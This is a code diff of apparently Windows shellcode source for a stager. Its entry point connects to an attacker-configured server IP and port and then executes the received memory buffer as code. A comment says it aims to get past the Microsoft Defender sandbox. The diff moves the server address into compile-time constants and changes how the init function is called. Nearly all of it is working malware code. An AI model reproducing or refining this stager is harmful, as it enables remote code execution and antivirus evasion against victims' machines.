@@ -1,24 +1,14 @@
-﻿#include "../shellcode.h"
+#include "../shellcode.h"
 #include "Common.h"
 
-SC_EXPORT_DATA(WORD, Port)
-SC_EXPORT_DATA(UCHAR, ip1)
-SC_EXPORT_DATA(UCHAR, ip2)
-SC_EXPORT_DATA(UCHAR, ip3)
-SC_EXPORT_DATA(UCHAR, ip4)
-//SC_EXPORT_DATA(BYTE, debugflag)
+// 跨段调用改为直接 REL32 调用，由导入脚本按最终 RVA 回填，不依赖 ImageBase。
+extern "C" void WINAPI export_InitEnv(PSCENV pEnv);
 
-typedef  void (WINAPI *InitEnv)(PSCENV pEnv);
-SC_EXPORT_DATA(InitEnv, import_InitEnv)
-//SC_EXPORT_DATA(InitEnv, import_adda)
-
-//typedef  bool (WINAPI* IsRunningInVM)(PSCENV pEnv);
-//SC_EXPORT_DATA(IsRunningInVM, import_IsRunningInVM)
 //函数入口点
 SC_EXPORT void first_ShellCodeOEP()
 {
 	SCENV env;
-	import_InitEnv(&env);
+	export_InitEnv(&env);
 	//env.m_pfnMessageBoxA(0, 0, 0, 0);
 	//沙箱 过微软自带的defender 沙箱
 	//-----------------------------------------
@@ -51,11 +41,11 @@ SC_EXPORT void first_ShellCodeOEP()
 	if (sock == INVALID_SOCKET) return;
 	serv_addr.sin_family = AF_INET;
 
-	serv_addr.sin_port = env.m_pfnHtons(Port);
-	serv_addr.sin_addr.S_un.S_un_b.s_b1 = ip1;
-	serv_addr.sin_addr.S_un.S_un_b.s_b2 = ip2;
-	serv_addr.sin_addr.S_un.S_un_b.s_b3 = ip3;
-	serv_addr.sin_addr.S_un.S_un_b.s_b4 = ip4;
+	serv_addr.sin_port = env.m_pfnHtons(SHELLCODE_SERVER_PORT);
+	serv_addr.sin_addr.S_un.S_un_b.s_b1 = SHELLCODE_SERVER_IP1;
+	serv_addr.sin_addr.S_un.S_un_b.s_b2 = SHELLCODE_SERVER_IP2;
+	serv_addr.sin_addr.S_un.S_un_b.s_b3 = SHELLCODE_SERVER_IP3;
+	serv_addr.sin_addr.S_un.S_un_b.s_b4 = SHELLCODE_SERVER_IP4;
 	
 	while (env.m_pfnConnect(sock, (struct sockaddr*)&serv_addr, sizeof(serv_addr)) == -1)
 	{
@@ -91,5 +81,5 @@ SC_EXPORT void first_ShellCodeOEP()
 			return;
 		}
 	}
-	((void(*)(WORD))execMem)(Port);
+	((void(*)(WORD))execMem)(SHELLCODE_SERVER_PORT);
 }
